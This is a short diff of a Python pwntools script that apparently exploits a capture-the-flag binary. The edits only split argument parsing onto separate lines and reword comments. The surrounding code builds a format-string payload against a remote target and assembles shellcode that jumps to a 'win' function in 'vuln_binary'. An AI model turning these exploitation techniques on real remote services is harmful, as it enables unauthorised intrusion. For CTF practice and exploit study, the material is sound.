@@ -10,7 +10,9 @@ if len(sys.argv) < 4:
     sys.exit()
 
 # Load args
-local_proxy_port, target_server, target_port = int(sys.argv[1]), sys.argv[2], int(sys.argv[3])
+local_proxy_port = int(sys.argv[1])
+target_server = sys.argv[2]
+target_port = int(sys.argv[3])
 
 # Setup context
 context.log_level = 'error'
@@ -80,10 +82,11 @@ payload = fmtstr_payload(FmtStr(exec_fmt).offset,
 ---
 
 ```python
+# Build shellcode that jumps to a func address
 def asm_jmp_to_func(func_addr):
     return asm('mov eax,' + str(hex(func_addr))) + asm('call eax')
 
-# Build shellcode that jumps to a func named 'win'
+# Invoke the above for a func named 'win'
 target_binary = ELF('./vuln_binary')
 jmp_to_win_shellcode = asm_jmp_to_func(target_binary.symbols['win'])
 
